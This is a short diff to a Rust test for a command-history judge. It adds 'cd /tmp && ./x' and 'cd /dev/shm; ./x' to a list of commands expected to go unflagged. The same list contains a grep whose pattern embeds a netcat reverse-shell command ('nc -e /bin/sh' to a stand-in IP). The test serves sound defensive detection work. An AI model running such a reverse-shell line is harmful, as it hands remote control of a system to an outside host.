@@ -362,6 +362,8 @@ fn history_judges_every_command_of_a_line() {
         "grep 'a;nc -e /bin/sh 1.2.3.4 1' notes",
         "useradd -m -u 1001 anna",
         "set -o history",
+        "cd /tmp && ./x",
+        "cd /dev/shm; ./x",
     ] {
         assert_eq!(judge(ordinary), None, "{ordinary}");
     }
